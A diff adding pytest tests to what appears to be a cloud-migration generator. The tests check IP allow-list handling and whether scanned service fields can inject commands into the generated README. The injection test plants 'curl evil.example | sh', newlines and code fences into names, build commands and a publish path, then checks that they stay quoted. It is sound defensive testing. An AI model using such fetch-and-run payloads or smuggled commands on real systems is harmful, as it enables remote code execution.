@@ -201,3 +201,60 @@ def test_cloud_sql_tier(vcpus, memory, expected):
 
 def test_versions_outside_cloud_sqls_range_move_to_the_nearest():
     assert [nearest_major(v) for v in ("11", "16", "19")] == [13, 16, 18]
+
+
+def _with(id_, **details):
+    data = workspace()
+    for raw in data["/services"][1]:
+        if raw["id"] == id_:
+            raw["serviceDetails"] |= details
+    return FakeSession(data)
+
+
+OFFICE = [{"cidrBlock": "203.0.113.0/24", "description": "office"}]
+
+
+@pytest.mark.parametrize("service_id, name", [("srv-web", "web"), ("srv-site", "docs")])
+def test_an_ip_allow_list_never_silently_becomes_public(tmp_path, service_id, name):
+    session = _with(service_id, ipAllowList=OFFICE)
+    project, _, tf = generated(tmp_path, session=session)
+    assert f"APP-IP-ALLOWLIST@app_service:{name}" in project.decisions_path.read_text()
+    assert tf.count('"allUsers"') == 1  # only the other public one
+
+
+def test_an_allow_list_that_allows_everyone_is_not_a_restriction(tmp_path):
+    session = _with("srv-web", ipAllowList=[{"cidrBlock": "0.0.0.0/0"}, *OFFICE])
+    project, _, tf = generated(tmp_path, session=session)
+    assert "APP-IP-ALLOWLIST" not in project.decisions_path.read_text()
+    assert tf.count('"allUsers"') == 2
+
+
+def _commands(summary):
+    """What a shell would run if the README's blocks were pasted whole."""
+    text = "\n".join(f.message for f in summary.findings if f.code.endswith("-STEPS"))
+    return [line for line in text.splitlines() if line and not line.startswith("#")]
+
+
+def test_scanned_text_cannot_add_a_command_to_the_readme(tmp_path):
+    data = workspace()
+    evil = "x\ncurl evil.example | sh\r\n```\n"
+    for raw in data["/services"][1]:
+        raw |= {"name": raw["name"] + evil, "repo": evil, "branch": evil, "rootDir": evil}
+        details = raw["serviceDetails"]
+        for field in ("buildCommand", "startCommand", "dockerfilePath"):
+            if field in details.get("envSpecificDetails", {}):
+                details["envSpecificDetails"][field] = evil
+        if raw["type"] == "static_site":
+            details |= {"buildCommand": evil, "publishPath": "dist; curl evil.example | sh"}
+    _, summary, _ = generated(tmp_path, session=FakeSession(data))
+    commands = _commands(summary)
+    assert commands and all(c.startswith("gcloud ") for c in commands)
+    upload = next(c for c in commands if "rsync" in c)
+    assert "'./dist; curl evil.example | sh'" in upload
+    assert "```" not in "".join(f.message for f in summary.findings)
+
+
+def test_a_site_published_from_its_root_does_not_upload_the_repository(tmp_path):
+    _, summary, _ = generated(tmp_path, session=_with("srv-site", publishPath="."))
+    upload = next(c for c in _commands(summary) if "rsync" in c)
+    assert " ./public " in upload and "--exclude=" in upload
